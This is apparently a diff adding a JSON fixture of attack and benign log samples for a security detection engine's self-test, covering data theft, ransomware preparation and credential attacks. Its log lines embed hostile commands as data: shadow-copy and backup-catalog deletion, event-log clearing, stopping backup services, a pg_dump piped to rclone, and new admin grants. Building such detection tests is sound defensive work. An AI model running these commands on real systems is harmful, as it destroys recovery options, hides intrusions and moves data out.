@@ -1,0 +1,593 @@
+{
+ "version": "2.3.0",
+ "description": "Attack and benign samples for the advanced detection engine. Attack samples list the rules that must fire; benign samples must produce zero findings. Used by sable.detections.selftest().",
+ "samples": [
+  {
+   "id": "atk_db_large_read",
+   "name": "Large customer table read",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_db_large_read"
+   ],
+   "description": "A single query returning hundreds of thousands of rows.",
+   "content": "ts=2026-12-20T10:00:00Z user=analyst src_ip=10.0.0.9 msg=\"SELECT * FROM customers WHERE state='NSW'\" rows=250000 table=customers\nts=2026-12-20T10:01:00Z user=analyst src_ip=10.0.0.9 msg=\"SELECT * FROM rewards_members\" rows=148000 table=rewards_members",
+   "format": "text"
+  },
+  {
+   "id": "atk_db_read_burst",
+   "name": "Burst of database reads across tables",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_db_read_burst"
+   ],
+   "description": "44 small SELECTs across 6 tables from one account in 7 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:00:06Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders\nts=2026-12-20T10:00:12Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM payments LIMIT 100\" rows=100 table=payments\nts=2026-12-20T10:00:18Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM members LIMIT 100\" rows=100 table=members\nts=2026-12-20T10:00:24Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM addresses LIMIT 100\" rows=100 table=addresses\nts=2026-12-20T10:00:30Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM rewards LIMIT 100\" rows=100 table=rewards\nts=2026-12-20T10:00:36Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:00:42Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders\nts=2026-12-20T10:00:48Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM payments LIMIT 100\" rows=100 table=payments\nts=2026-12-20T10:00:54Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM members LIMIT 100\" rows=100 table=members\nts=2026-12-20T10:01:00Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM addresses LIMIT 100\" rows=100 table=addresses\nts=2026-12-20T10:01:06Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM rewards LIMIT 100\" rows=100 table=rewards\nts=2026-12-20T10:01:12Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:01:18Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders\nts=2026-12-20T10:01:24Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM payments LIMIT 100\" rows=100 table=payments\nts=2026-12-20T10:01:30Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM members LIMIT 100\" rows=100 table=members\nts=2026-12-20T10:01:36Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM addresses LIMIT 100\" rows=100 table=addresses\nts=2026-12-20T10:01:42Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM rewards LIMIT 100\" rows=100 table=rewards\nts=2026-12-20T10:01:48Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:01:54Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders\nts=2026-12-20T10:02:00Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM payments LIMIT 100\" rows=100 table=payments\nts=2026-12-20T10:02:06Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM members LIMIT 100\" rows=100 table=members\nts=2026-12-20T10:02:12Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM addresses LIMIT 100\" rows=100 table=addresses\nts=2026-12-20T10:02:18Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM rewards LIMIT 100\" rows=100 table=rewards\nts=2026-12-20T10:02:24Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:02:30Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders\nts=2026-12-20T10:02:36Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM payments LIMIT 100\" rows=100 table=payments\nts=2026-12-20T10:02:42Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM members LIMIT 100\" rows=100 table=members\nts=2026-12-20T10:02:48Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM addresses LIMIT 100\" rows=100 table=addresses\nts=2026-12-20T10:02:54Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM rewards LIMIT 100\" rows=100 table=rewards\nts=2026-12-20T10:03:00Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:03:06Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders\nts=2026-12-20T10:03:12Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM payments LIMIT 100\" rows=100 table=payments\nts=2026-12-20T10:03:18Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM members LIMIT 100\" rows=100 table=members\nts=2026-12-20T10:03:24Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM addresses LIMIT 100\" rows=100 table=addresses\nts=2026-12-20T10:03:30Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM rewards LIMIT 100\" rows=100 table=rewards\nts=2026-12-20T10:03:36Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:03:42Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders\nts=2026-12-20T10:03:48Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM payments LIMIT 100\" rows=100 table=payments\nts=2026-12-20T10:03:54Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM members LIMIT 100\" rows=100 table=members\nts=2026-12-20T10:04:00Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM addresses LIMIT 100\" rows=100 table=addresses\nts=2026-12-20T10:04:06Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM rewards LIMIT 100\" rows=100 table=rewards\nts=2026-12-20T10:04:12Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM customers LIMIT 100\" rows=100 table=customers\nts=2026-12-20T10:04:18Z user=svc_report src_ip=10.0.0.20 msg=\"SELECT id, email FROM orders LIMIT 100\" rows=100 table=orders",
+   "format": "ndjson"
+  },
+  {
+   "id": "atk_bulk_export",
+   "name": "Bulk export of member records",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_bulk_export"
+   ],
+   "description": "Export job writing 48,000 member rows.",
+   "content": "ts=2026-12-20T10:00:00Z user=analyst src_ip=10.0.0.9 msg=\"export members to csv\" rows=48000 file=/tmp/members.csv\nts=2026-12-20T10:01:00Z user=analyst src_ip=10.0.0.9 msg=\"download members csv complete\" rows=48000 file=/tmp/members.csv",
+   "format": "text"
+  },
+  {
+   "id": "atk_dump_tool",
+   "name": "Database dump tool on a server",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_dump_tool"
+   ],
+   "description": "pg_dump followed by rclone copy.",
+   "content": "ts=2026-12-20T10:00:00Z user=ops src_ip=10.0.0.4 msg=\"pg_dump -U shop -Fc shopdb > /tmp/shopdb.dump\"\nts=2026-12-20T10:04:00Z user=ops src_ip=10.0.0.4 msg=\"rclone copy /tmp/shopdb.dump remote:transfer\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_large_outbound",
+   "name": "Single very large outbound transfer",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_large_outbound"
+   ],
+   "description": "One flow sending 850 MB out.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=10.0.0.30 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=850000000 bytes_in=1200",
+   "format": "jsonl"
+  },
+  {
+   "id": "atk_outbound_burst",
+   "name": "Many outbound transfers from one host",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_outbound_burst"
+   ],
+   "description": "16 x 30 MB outbound flows in 8 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:00:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:01:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:01:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:02:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:02:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:03:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:03:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:04:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:04:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:05:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:05:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:06:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:06:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:07:00Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900\nts=2026-12-20T10:07:30Z src_ip=10.0.0.31 dst_ip=45.33.32.99 proto=tcp action=allow bytes_out=30000000 bytes_in=900",
+   "format": "jsonl"
+  },
+  {
+   "id": "atk_new_admin",
+   "name": "New superuser / local admin account",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_new_admin_account"
+   ],
+   "description": "New DB superuser and a new local administrator.",
+   "content": "ts=2026-12-20T10:00:00Z actor=dbadmin src_ip=10.0.0.12 msg=\"GRANT ALL PRIVILEGES ON *.* TO 'backup2'@'%'\"\nts=2026-12-20T10:02:00Z host=dc01 user=attacker msg=\"net localgroup administrators svc_backup /add\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_stolen_session",
+   "name": "Replayed session cookie from a new device",
+   "category": "data_theft",
+   "attack": true,
+   "expected_rules": [
+    "dt_stolen_session"
+   ],
+   "description": "Session hijack warning lines.",
+   "content": "ts=2026-12-20T10:00:00Z user=alice src_ip=45.33.32.7 msg=\"session cookie replayed from a new device\" session_id=9f2a ip_changed=true ua_changed=true\nts=2026-12-20T10:01:00Z user=alice src_ip=45.33.32.7 msg=\"account settings viewed using session without fresh login\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_shadow_copy",
+   "name": "Shadow copies deleted",
+   "category": "ransomware",
+   "attack": true,
+   "expected_rules": [
+    "rw_shadow_copy_delete"
+   ],
+   "description": "Classic pre-encryption backup deletion.",
+   "content": "ts=2026-12-20T10:00:00Z host=dc01 user=admin msg=\"vssadmin delete shadows /all /quiet\"\nts=2026-12-20T10:00:12Z host=dc01 user=admin msg=\"wmic shadowcopy delete\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_backup_tamper",
+   "name": "Recovery and backup catalog tampered",
+   "category": "ransomware",
+   "attack": true,
+   "expected_rules": [
+    "rw_backup_tamper"
+   ],
+   "description": "Recovery disabled and backup catalog deleted.",
+   "content": "ts=2026-12-20T10:00:00Z host=fs01 user=admin msg=\"bcdedit /set recoveryenabled no\"\nts=2026-12-20T10:01:00Z host=fs01 user=admin msg=\"wbadmin delete catalog -quiet\"\nts=2026-12-20T10:02:00Z host=fs01 user=admin msg=\"Remove-Item D:\\Backups\\* -Recurse -Force\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_log_clear",
+   "name": "Security log cleared",
+   "category": "ransomware",
+   "attack": true,
+   "expected_rules": [
+    "rw_security_log_clear"
+   ],
+   "description": "Event logs wiped.",
+   "content": "ts=2026-12-20T10:00:00Z host=ws07 user=admin msg=\"wevtutil cl Security\"\nts=2026-12-20T10:01:00Z host=ws07 user=admin msg=\"Clear-EventLog -LogName System\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_backup_stop",
+   "name": "Backup service stopped",
+   "category": "ransomware",
+   "attack": true,
+   "expected_rules": [
+    "rw_backup_service_stop"
+   ],
+   "description": "Backup agents stopped before encryption.",
+   "content": "ts=2026-12-20T10:00:00Z host=srv-backup user=admin msg=\"net stop wbengine\"\nts=2026-12-20T10:00:30Z host=srv-backup user=admin msg=\"sc stop VeeamBackupSvc\"\nts=2026-12-20T10:01:00Z host=backup01 user=admin msg=\"systemctl stop backup-agent\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_mass_rename",
+   "name": "Mass rename to .locked",
+   "category": "ransomware",
+   "attack": true,
+   "expected_rules": [
+    "rw_mass_rename"
+   ],
+   "description": "8 renames to .locked in under 2 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4000.pdf.locked\" action=rename msg=\"renamed invoice_4000.pdf to invoice_4000.pdf.locked\"\nts=2026-12-20T10:00:12Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4001.pdf.locked\" action=rename msg=\"renamed invoice_4001.pdf to invoice_4001.pdf.locked\"\nts=2026-12-20T10:00:24Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4002.pdf.locked\" action=rename msg=\"renamed invoice_4002.pdf to invoice_4002.pdf.locked\"\nts=2026-12-20T10:00:36Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4003.pdf.locked\" action=rename msg=\"renamed invoice_4003.pdf to invoice_4003.pdf.locked\"\nts=2026-12-20T10:00:48Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4004.pdf.locked\" action=rename msg=\"renamed invoice_4004.pdf to invoice_4004.pdf.locked\"\nts=2026-12-20T10:01:00Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4005.pdf.locked\" action=rename msg=\"renamed invoice_4005.pdf to invoice_4005.pdf.locked\"\nts=2026-12-20T10:01:12Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4006.pdf.locked\" action=rename msg=\"renamed invoice_4006.pdf to invoice_4006.pdf.locked\"\nts=2026-12-20T10:01:24Z host=fs01 user=svc path=\"D:\\\\Shares\\\\Finance\\\\invoice_4007.pdf.locked\" action=rename msg=\"renamed invoice_4007.pdf to invoice_4007.pdf.locked\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_ransom_ext_spray",
+   "name": "Files given a LockBit extension",
+   "category": "ransomware",
+   "attack": true,
+   "expected_rules": [
+    "rw_ransom_ext_spray"
+   ],
+   "description": "12 files renamed to .lockbit in 3 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2026.xlsx.lockbit\" action=modify\nts=2026-12-20T10:00:18Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2025.xlsx.lockbit\" action=modify\nts=2026-12-20T10:00:36Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2024.xlsx.lockbit\" action=modify\nts=2026-12-20T10:00:54Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2023.xlsx.lockbit\" action=modify\nts=2026-12-20T10:01:12Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2022.xlsx.lockbit\" action=modify\nts=2026-12-20T10:01:30Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2021.xlsx.lockbit\" action=modify\nts=2026-12-20T10:01:48Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2020.xlsx.lockbit\" action=modify\nts=2026-12-20T10:02:06Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2019.xlsx.lockbit\" action=modify\nts=2026-12-20T10:02:24Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2018.xlsx.lockbit\" action=modify\nts=2026-12-20T10:02:42Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2017.xlsx.lockbit\" action=modify\nts=2026-12-20T10:03:00Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2016.xlsx.lockbit\" action=modify\nts=2026-12-20T10:03:18Z host=fs02 user=svc path=\"D:\\\\Data\\\\budget_2015.xlsx.lockbit\" action=modify",
+   "format": "text"
+  },
+  {
+   "id": "atk_ransom_note",
+   "name": "Ransom note dropped",
+   "category": "ransomware",
+   "attack": true,
+   "expected_rules": [
+    "rw_ransom_note"
+   ],
+   "description": "Ransom note files created in shared folders.",
+   "content": "ts=2026-12-20T10:00:00Z host=fs01 user=svc path=\"C:\\\\Users\\\\Public\\\\README_RESTORE_FILES.txt\" action=created msg=\"file written\"\nts=2026-12-20T10:00:06Z host=fs01 user=svc path=\"D:\\\\README_RESTORE_FILES.txt\" action=created msg=\"file written\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_password_spray",
+   "name": "Password spraying across accounts",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_password_spray"
+   ],
+   "description": "15 failed logins from one IP against 8 usernames.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.23 user=david action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:00:30Z src_ip=45.33.32.23 user=emma action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:01:00Z src_ip=45.33.32.23 user=liam action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:01:30Z src_ip=45.33.32.23 user=olivia action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:02:00Z src_ip=45.33.32.23 user=noah action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:02:30Z src_ip=45.33.32.23 user=mia action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:03:00Z src_ip=45.33.32.23 user=jack action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:03:30Z src_ip=45.33.32.23 user=zoe action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:04:00Z src_ip=45.33.32.23 user=david action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:04:30Z src_ip=45.33.32.23 user=emma action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:05:00Z src_ip=45.33.32.23 user=liam action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:05:30Z src_ip=45.33.32.23 user=olivia action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:06:00Z src_ip=45.33.32.23 user=noah action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:06:30Z src_ip=45.33.32.23 user=mia action=login result=login_failed msg=\"login failed: bad password\"\nts=2026-12-20T10:07:00Z src_ip=45.33.32.23 user=jack action=login result=login_failed msg=\"login failed: bad password\"",
+   "format": "jsonl"
+  },
+  {
+   "id": "atk_credential_stuffing",
+   "name": "Credential stuffing wave",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_credential_stuffing",
+    "cr_password_spray"
+   ],
+   "description": "40 failed logins from one IP across 22 usernames in 12 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.51 user=user0 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:00:18Z src_ip=45.33.32.51 user=user1 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:00:36Z src_ip=45.33.32.51 user=user2 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:00:54Z src_ip=45.33.32.51 user=user3 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:01:12Z src_ip=45.33.32.51 user=user4 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:01:30Z src_ip=45.33.32.51 user=user5 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:01:48Z src_ip=45.33.32.51 user=user6 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:02:06Z src_ip=45.33.32.51 user=user7 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:02:24Z src_ip=45.33.32.51 user=user8 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:02:42Z src_ip=45.33.32.51 user=user9 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:03:00Z src_ip=45.33.32.51 user=user10 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:03:18Z src_ip=45.33.32.51 user=user11 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:03:36Z src_ip=45.33.32.51 user=user12 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:03:54Z src_ip=45.33.32.51 user=user13 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:04:12Z src_ip=45.33.32.51 user=user14 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:04:30Z src_ip=45.33.32.51 user=user15 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:04:48Z src_ip=45.33.32.51 user=user16 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:05:06Z src_ip=45.33.32.51 user=user17 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:05:24Z src_ip=45.33.32.51 user=user18 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:05:42Z src_ip=45.33.32.51 user=user19 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:06:00Z src_ip=45.33.32.51 user=user20 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:06:18Z src_ip=45.33.32.51 user=user21 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:06:36Z src_ip=45.33.32.51 user=user0 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:06:54Z src_ip=45.33.32.51 user=user1 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:07:12Z src_ip=45.33.32.51 user=user2 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:07:30Z src_ip=45.33.32.51 user=user3 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:07:48Z src_ip=45.33.32.51 user=user4 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:08:06Z src_ip=45.33.32.51 user=user5 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:08:24Z src_ip=45.33.32.51 user=user6 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:08:42Z src_ip=45.33.32.51 user=user7 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:09:00Z src_ip=45.33.32.51 user=user8 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:09:18Z src_ip=45.33.32.51 user=user9 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:09:36Z src_ip=45.33.32.51 user=user10 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:09:54Z src_ip=45.33.32.51 user=user11 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:10:12Z src_ip=45.33.32.51 user=user12 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:10:30Z src_ip=45.33.32.51 user=user13 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:10:48Z src_ip=45.33.32.51 user=user14 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:11:06Z src_ip=45.33.32.51 user=user15 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:11:24Z src_ip=45.33.32.51 user=user16 action=login result=login_failed msg=\"authentication failure\"\nts=2026-12-20T10:11:42Z src_ip=45.33.32.51 user=user17 action=login result=login_failed msg=\"authentication failure\"",
+   "format": "jsonl"
+  },
+  {
+   "id": "atk_single_account_bruteforce",
+   "name": "Brute force on root",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_single_account_bruteforce"
+   ],
+   "description": "16 failed root logins in 4 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:00:15Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:00:30Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:00:45Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:01:00Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:01:15Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:01:30Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:01:45Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:02:00Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:02:15Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:02:30Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:02:45Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:03:00Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:03:15Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:03:30Z src_ip=45.33.32.60 user=root action=ssh result=login_failed msg=\"failed password for root\"\nts=2026-12-20T10:03:45Z src_ip=45.33.32.61 user=root action=ssh result=login_failed msg=\"failed password for root\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_fail_then_success",
+   "name": "Failures then a successful login",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_fail_then_success"
+   ],
+   "description": "6 failures then a success for jsmith.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.61 user=jsmith msg=\"login failed for jsmith\" result=failure\nts=2026-12-20T10:01:00Z src_ip=45.33.32.61 user=jsmith msg=\"login failed for jsmith\" result=failure\nts=2026-12-20T10:02:00Z src_ip=45.33.32.61 user=jsmith msg=\"login failed for jsmith\" result=failure\nts=2026-12-20T10:03:00Z src_ip=45.33.32.61 user=jsmith msg=\"login failed for jsmith\" result=failure\nts=2026-12-20T10:04:00Z src_ip=45.33.32.61 user=jsmith msg=\"login failed for jsmith\" result=failure\nts=2026-12-20T10:05:00Z src_ip=45.33.32.61 user=jsmith msg=\"login failed for jsmith\" result=failure\nts=2026-12-20T10:06:00Z src_ip=45.33.32.61 user=jsmith msg=\"login successful\" status=success",
+   "format": "text"
+  },
+  {
+   "id": "atk_impossible_travel",
+   "name": "Sydney to New York in 90 minutes",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_impossible_travel"
+   ],
+   "description": "Same user, two countries 15,000 km apart, 90 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z user=alice action=login status=success country=AU src_ip=203.0.113.21\nts=2026-12-20T11:30:00Z user=alice action=login status=success country=US src_ip=203.0.113.22",
+   "format": "text"
+  },
+  {
+   "id": "atk_mfa_fatigue",
+   "name": "MFA push fatigue",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_mfa_fatigue"
+   ],
+   "description": "Five MFA prompts, all denied.",
+   "content": "ts=2026-12-20T10:00:00Z user=maria src_ip=45.33.32.23 action=mfa_push result=denied\nts=2026-12-20T10:01:30Z user=maria src_ip=45.33.32.23 action=mfa_push result=denied\nts=2026-12-20T10:03:00Z user=maria src_ip=45.33.32.23 action=mfa_push result=denied\nts=2026-12-20T10:04:30Z user=maria src_ip=45.33.32.23 action=mfa_push result=denied\nts=2026-12-20T10:06:00Z user=maria src_ip=45.33.32.23 action=mfa_push result=denied",
